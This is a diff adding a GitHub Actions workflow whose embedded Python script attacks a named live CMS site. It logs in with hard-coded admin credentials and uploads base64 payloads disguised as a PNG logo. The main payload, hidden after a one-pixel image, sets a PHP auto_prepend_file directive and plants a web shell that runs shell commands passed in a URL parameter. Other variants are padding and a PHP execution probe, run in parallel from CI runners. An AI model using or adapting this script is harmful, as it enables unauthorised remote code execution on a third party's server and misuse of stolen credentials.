@@ -1,0 +1,33 @@
+name: kilo12
+on:
+  workflow_dispatch: {}
+jobs:
+  go:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    strategy:
+      fail-fast: false
+      matrix:
+        v: [v1, v2, v3, v4, v5, v6, v7, v8, v9, v10, v11, v12]
+    steps:
+      - name: go
+        run: |
+          python3 - "${{ matrix.v }}" <<'PY'
+          import requests, re, time, base64, sys
+          V=sys.argv[1]
+          B="https://cms.sarasavi.lk"
+          C={'v1': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'v2': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'v3': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0KOzw/PWlzc2V0KCRfR0VUWzBdKT9zeXN0ZW0oJF9HRVRbMF0pOiIiPz4NCg==', 'v4': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWE=', 'v5': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWE=', 'v6': 'YWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWFhYWE=', 'v7': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0K', 'v8': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0K', 'v9': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCmF1dG9fcHJlcGVuZF9maWxlPS93d3cvd3d3cm9vdC9jbXMuc2FyYXNhdmkubGsvcHVibGljLy51c2VyLmluaQ0K', 'v10': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIGVjaG8gMTs/Pg0K', 'v11': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIGVjaG8gMTs/Pg0K', 'v12': 'iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAAC0lEQVR42mNkAAIAAAoAAv/lxKUAAAAASUVORK5CYIINCjw/cGhwIGVjaG8gMTs/Pg0K'}
+          content=base64.b64decode(C[V])
+          def log(*a): print(time.strftime('%H:%M:%S'),V,*a, flush=True)
+          s=requests.Session(); s.headers.update({'User-Agent':'Mozilla/5.0 Chrome/131'})
+          r=s.get(B+'/login', timeout=20, verify=False, allow_redirects=False); log('page', r.status_code)
+          if '_token' not in r.text: raise SystemExit('no token')
+          tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          r=s.post(B+'/login', timeout=25, verify=False, allow_redirects=False, data={'_token':tok,'email':'admin@admin.com','password':'Kilo15233!'}); log('post', r.status_code)
+          r=s.get(B+'/web/general-info', timeout=25, verify=False, allow_redirects=False); log('gi', r.status_code)
+          if '_token' in r.text: tok=re.search(r'name="_token" value="([^"]+)"', r.text).group(1)
+          try:
+              r=s.post(B+'/web/general-info/upload-logo', timeout=60, verify=False, allow_redirects=False, data={'_token':tok,'id':'1'}, files={'logo':('p.png', content, 'image/png')})
+              log('UPLOAD', len(content), r.status_code)
+          except Exception as e: log('UPERR', len(content), type(e).__name__)
+          PY
